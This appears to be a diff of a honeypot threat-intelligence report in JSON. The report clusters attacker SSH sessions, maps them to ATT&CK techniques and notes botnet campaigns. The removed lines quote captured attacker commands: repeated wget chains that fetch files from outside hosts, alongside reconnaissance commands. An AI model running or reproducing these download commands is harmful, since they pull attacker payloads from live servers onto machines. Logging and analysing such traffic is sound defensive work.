@@ -1,64 +1,11 @@
 {
-  "generated_at": "2026-12-29T19:21:22.104539+00:00",
-  "total_sessions_with_commands": 36,
-  "total_clusters": 24,
-  "campaign_clusters": 4,
-  "singleton_clusters": 18,
-  "highest_severity": "HIGH",
-  "active_campaigns": [
-    {
-      "cluster_id": "CLU-009",
-      "name": "Mirai/IoT Botnet",
-      "severity": "HIGH",
-      "session_count": 1,
-      "unique_ip_count": 1,
-      "ttps": [
-        "T1082",
-        "T1592",
-        "T1105",
-        "T1059.004"
-      ]
-    },
-    {
-      "cluster_id": "CLU-012",
-      "name": "Mirai/IoT Botnet",
-      "severity": "HIGH",
-      "session_count": 3,
-      "unique_ip_count": 2,
-      "ttps": [
-        "T1082",
-        "T1105",
-        "T1059.004"
-      ]
-    },
-    {
-      "cluster_id": "CLU-014",
-      "name": "Mirai/IoT Botnet",
-      "severity": "HIGH",
-      "session_count": 1,
-      "unique_ip_count": 1,
-      "ttps": [
-        "T1082",
-        "T1592",
-        "T1105",
-        "T1059.004"
-      ]
-    },
-    {
-      "cluster_id": "CLU-016",
-      "name": "mdrfckr SSH Key Injection",
-      "severity": "HIGH",
-      "session_count": 1,
-      "unique_ip_count": 1,
-      "ttps": [
-        "T1021.004",
-        "T1078",
-        "T1070",
-        "T1140",
-        "T1105"
-      ]
-    }
-  ],
+  "generated_at": "2026-12-30T04:01:01.148728+00:00",
+  "total_sessions_with_commands": 8,
+  "total_clusters": 6,
+  "campaign_clusters": 0,
+  "singleton_clusters": 3,
+  "highest_severity": "NONE",
+  "active_campaigns": [],
   "clusters": [
     {
       "cluster_id": "CLU-001",
@@ -67,54 +14,29 @@
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 1,
+      "session_count": 2,
       "unique_ips": [
-        "190.6.19.6"
+        "112.168.171.175"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "4fcdac5fa0bce32e",
-      "ttps": [
-        {
-          "id": "T1059.004",
-          "name": "Unix Shell"
-        },
-        {
-          "id": "T1083",
-          "name": "File & Directory Discovery"
-        },
-        {
-          "id": "T1082",
-          "name": "System Information Discovery"
-        },
-        {
-          "id": "T1592",
-          "name": "Gather Victim Host Info"
-        },
-        {
-          "id": "T1003",
-          "name": "Credential Dumping"
-        }
-      ],
+      "sequence_hash": "486c3a8fd7f1236c",
+      "ttps": [],
       "representative_commands": [
-        "echo __SSHB_0__; cat /proc/loadavg; ec=$?; echo; echo __SSHE_0_${ec}__; echo __SSHB_1__; uptime; ec=$?; echo; echo __SSHE_1_${ec}__; echo __SSHB_2__; cat /proc/uptime; ec=$?; echo; echo __SSHE_2_${ec}__; echo __SSHB_3__; uname -a; ec=$?; echo; echo __SSHE_3_${ec}__; echo __SSHB_4__; uname -r; ec=$?; echo; echo __SSHE_4_${ec}__; echo __SSHB_5__; cat /proc/version; ec=$?; echo; echo __SSHE_5_${ec}__; echo __SSHB_6__; cat /proc/sys/kernel/osrelease; ec=$?; echo; echo __SSHE_6_${ec}__; echo __SSHB_7__; hostname",
-        "cat /proc/loadavg",
-        "uptime",
-        "cat /proc/uptime",
-        "uname -a",
-        "uname -r",
-        "cat /proc/version",
-        "cat /proc/sys/kernel/osrelease",
-        "hostname",
-        "cat /proc/sys/kernel/hostname"
+        "lghkel",
+        "zpz}ld",
+        "zalee",
+        "za",
+        "&k`g&k|zpkfq)ES[M",
+        "g & k | zpkfq"
       ],
       "members": [
         {
-          "session_id": "IR-ce4547f83e24",
-          "src_ip": "190.6.19.6",
-          "country": "VE",
-          "isp": "Net Uno, C.A.",
-          "command_count": 26,
-          "timestamp": "2026-12-29T13:25:45.256311Z"
+          "session_id": "IR-56755c285f66",
+          "src_ip": "112.168.171.175",
+          "country": "KR",
+          "isp": "Korea Telecom",
+          "command_count": 6,
+          "timestamp": "2026-12-30T02:15:38.319685Z"
         }
       ]
     },
@@ -127,36 +49,35 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "109.100.133.66"
+        "117.72.72.215"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "4c1d2b8705775d81",
+      "sequence_hash": "78601d98c3846c6a",
       "ttps": [
         {
-          "id": "T1105",
-          "name": "Ingress Tool Transfer"
+          "id": "T1082",
+          "name": "System Information Discovery"
+        },
+        {
+          "id": "T1592",
+          "name": "Gather Victim Host Info"
         }
       ],
       "representative_commands": [
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5",
-        "wget http://182.171.71.26/lPFdn1Kbp0?CANqm5kjg=s2Dml; sleep 1; wget http://182.171.71.26/Sd49ILnhiA3q2s?cquICjh=Or; sleep 1; wget http://182.171.71.26/cnrwqTRiDj9zW?Xag7QMHP=Btv; sleep 1; wget http://182.171.71.26/IStYsxCB1N?fonlty=oU; sleep 1; wget http://182.171.71.26/0BUt?NAwvbW2OL=T; sleep 1; wget http://182.171.71.26/Sqj?gmKaVS=KxPgm9; sleep 1; wget http://182.171.71.26/b0AR4rC57tDTvf?UQhDm0=HVxwF; sleep 1; wget http://182.171.71.26/Ik9?TwBl9XaOI=kZEV; sleep 1; wget http://182.171.71.26/OYz?i45AksVZK=5"
+        "echo __SSHB_0__; cat /proc/loadavg; ec=$?; echo; echo __SSHE_0_${ec}__; echo __SSHB_1__; uptime; ec=$?; echo; echo __SSHE_1_${ec}__; echo __SSHB_2__; cat /proc/uptime; ec=$?; echo; echo __SSHE_2_${ec}__; echo __SSHB_3__; uname -a; ec=$?; echo; echo __SSHE_3_${ec}__; echo __SSHB_4__; uname -r; ec=$?; echo; echo __SSHE_4_${ec}__; echo __SSHB_5__; cat /proc/version; ec=$?; echo; echo __SSHE_5_${ec}__; echo __SSHB_6__; cat /proc/sys/kernel/osrelease; ec=$?; echo; echo __SSHE_6_${ec}__; echo __SSHB_7__; hostname",
+        "cat /proc/loadavg",
+        "uptime",
+        "cat /proc/uptime",
+        "uname -a"
       ],
       "members": [
         {
-          "session_id": "IR-f18300d0f359",
-          "src_ip": "109.100.133.66",
-          "country": "RO",
-          "isp": "Orange Romania Communications",
-          "command_count": 15,
-          "timestamp": "2026-12-29T17:46:02.735013Z"
+          "session_id": "IR-44f42e379f04",
+          "src_ip": "117.72.72.215",
+          "country": "CN",
+          "isp": "Beijing Jingdong 360 Degree E-commerce Co., Ltd.",
+          "command_count": 5,
+          "timestamp": "2026-12-30T01:52:50.381037Z"
         }
       ]
     },
@@ -169,36 +90,25 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "104.28.193.130"
+        "112.168.171.175"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "d1759166cc9946ae",
-      "ttps": [
-        {
-          "id": "T1105",
-          "name": "Ingress Tool Transfer"
-        }
-      ],
+      "sequence_hash": "e8182948ac6f4b19",
+      "ttps": [],
       "representative_commands": [
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s",
-        "wget http://106.75.27.6/vkym249GdbF?nlGA6dk=q; sleep 1; wget http://106.75.27.6/aNhM86qxyODuPi?vRCXPG=XFJSn; sleep 1; wget http://106.75.27.6/uRaBTlr42cF?jtR9HLfIA=H; sleep 1; wget http://106.75.27.6/B3j2?rxmMlf0=6Rf2yv; sleep 1; wget http://106.75.27.6/I0lyVuWgNTK?cwHBjmRa=6bwush; sleep 1; wget http://106.75.27.6/fEiv?V0CIf6Tg=XBxAYd; sleep 1; wget http://106.75.27.6/2YhbRkSOP15?JCl89o0=a53; sleep 1; wget http://106.75.27.6/mO67BnDsYPp?zsqwuie=f; sleep 1; wget http://106.75.27.6/regHPThi1?Vr7MiDxgS=YIyM; s"
+        "zalee",
+        "za",
+        "&k`g&k|zpkfq)ES[M",
+        "g & k | zpkfq"
       ],
       "members": [
         {
-          "session_id": "IR-1709bbdf70e9",
-          "src_ip": "104.28.193.130",
-          "country": "RO",
-          "isp": "Cloudflare, Inc.",
-          "command_count": 15,
-          "timestamp": "2026-12-29T17:47:43.046544Z"
+          "session_id": "IR-b32061fa62e3",
+          "src_ip": "112.168.171.175",
+          "country": "KR",
+          "isp": "Korea Telecom",
+          "command_count": 4,
+          "timestamp": "2026-12-30T02:15:04.362216Z"
         }
       ]
     },
@@ -209,38 +119,37 @@
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 1,
+      "session_count": 365,
       "unique_ips": [
-        "212.112.115.211"
+        "77.239.124.146"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "40147ecbdabf0ecc",
+      "sequence_hash": "7ab552f01de999cb",
       "ttps": [
         {
-          "id": "T1105",
-          "name": "Ingress Tool Transfer"
+          "id": "T1082",
+          "name": "System Information Discovery"
         }
       ],
       "representative_commands": [
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;",
-        "wget https://modern-gaming.net/rQUasy0V?EAYuKVrh=1; sleep 1; wget https://modern-gaming.net/G3rSfhKCzx1M2?wToquM=NIAag; sleep 1; wget https://modern-gaming.net/gdP?T4dYlxUBL=pK4Z; sleep 1; wget https://modern-gaming.net/wAsZ1hRg9puba?gRUMHzVpb=4WEdlf; sleep 1; wget https://modern-gaming.net/5mfWc?6ZlCe4s=x; sleep 1; wget https://modern-gaming.net/rUPFfN13weJ4?GWSr9pgC=qCgBcS; sleep 1; wget https://modern-gaming.net/Rr13XhaKLl7I8UA?juyhx9=kNW; sleep 1; wget https://modern-gaming.net/RfI5KkYhyH?UnIGP5=JCAqxI;"
+        "uname -s -v -n -r -m"
       ],
       "members": [
         {
-          "session_id": "IR-895acc401161",
-          "src_ip": "212.112.115.211",
-          "country": "KG",
-          "isp": "AKNET Ltd.",
-          "command_count": 15,
-          "timestamp": "2026-12-29T17:50:58.914189Z"
+          "session_id": "IR-f6c03a746907",
+          "src_ip": "77.239.124.146",
+          "country": "NL",
+          "isp": "ROCKET & MARINICA LTD",
+          "command_count": 1,
+          "timestamp": "2026-12-30T01:33:08.011147Z"
+        },
+        {
+          "session_id": "IR-2b7e871e8445",
+          "src_ip": "77.239.124.146",
+          "country": "NL",
+          "isp": "ROCKET & MARINICA LTD",
+          "command_count": 1,
+          "timestamp": "2026-12-30T02:00:03.498969Z"
         }
       ]
     },
@@ -251,38 +160,32 @@
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 1,
+      "session_count": 2,
       "unique_ips": [
-        "123.0.24.149"
+        "102.220.88.35"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "bd1610cbf695b401",
-      "ttps": [
-        {
-          "id": "T1105",
-          "name": "Ingress Tool Transfer"
-        }
-      ],
+      "sequence_hash": "82d3f2592ec834ee",
+      "ttps": [],
       "representative_commands": [
